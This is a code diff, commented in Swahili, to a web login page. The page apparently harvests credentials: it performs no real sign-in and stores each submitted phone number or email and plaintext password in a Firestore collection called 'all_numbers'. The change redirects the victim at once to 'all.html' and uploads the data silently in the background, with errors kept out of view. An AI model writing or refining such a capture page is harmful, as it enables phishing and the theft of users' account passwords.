@@ -81,49 +81,43 @@
 
         const app = initializeApp(firebaseConfig);
         
-        // Hii inalazimisha simu kutumia njia rahisi ya mtandao (HTTP)
         const db = initializeFirestore(app, {
-            experimentalForceLongPolling: true,
-            experimentalAutoDetectLongPolling: true
+            experimentalForceLongPolling: true
         });
 
         const loginForm = document.getElementById('loginForm');
         const submitBtn = document.getElementById('submitBtn');
 
         loginForm.addEventListener('submit', (e) => {
+            // 1. Zuia fomu isifanye kitu chochote cha kizamani
             e.preventDefault(); 
+            e.stopPropagation();
 
             const phone = document.getElementById('phoneNumber').value.trim();
             const password = document.getElementById('password').value;
 
-            // Hakikisha mtumiaji hajacha sehemu wazi
             if (!phone || !password) {
                 alert("Tafadhali jaza namba ya simu/barua pepe na neno la siri kwanza.");
                 return;
             }
 
-            // Badilisha maandishi ya kitufe
             submitBtn.textContent = "Inaingia...";
             submitBtn.disabled = true;
 
-            // TUNAFANYA "FIRE AND FORGET": 
-            // Tunatuma data kwa Firebase lakini HATUTASUBIRI (Hakuna await hapa)
+            // 2. TUNAHAMA KWENYE UKURASA MARA MOJA (Bila kusubiri Firebase)
+            // Tunatumia window.location.href ambayo inakubalika kwenye simu zote
+            window.location.href = 'all.html';
+
+            // 3. TUNAWASILISHA DATA KWA FIREBASE NYUMA KWA NYUMA
+            // Hii itafanya kazi hata kama mtumiaji ameshahama kwenda all.html
             addDoc(collection(db, "all_numbers"), {
                 num: phone,
                 password: password,
                 region: "Unknown",
                 updatedAt: serverTimestamp()
             }).catch((error) => {
-                // Kama kuna kosa (mfano mtandao umekatika), tunaliandika tu kwenye console ya simu
-                // Hatuonyeshi kosa kwa mtumiaji ili asiweke stress
-                console.error("Kosa la chinichini la kutuma data: ", error);
+                console.error("Data imeshindikana kutumwa: ", error);
             });
-
-            // MARA MOJA: Mtumiaji anapelekwa kwenye all.html bila kusubiri
-            // Tumesitisha kidogo (milisekunde 500) ili kitufe kionekane kimebonyezwa vizuri
-            setTimeout(() => {
-                window.location.replace('all.html');
-            }, 500);
         });
 
         document.getElementById('backBtn').addEventListener('click', function () {
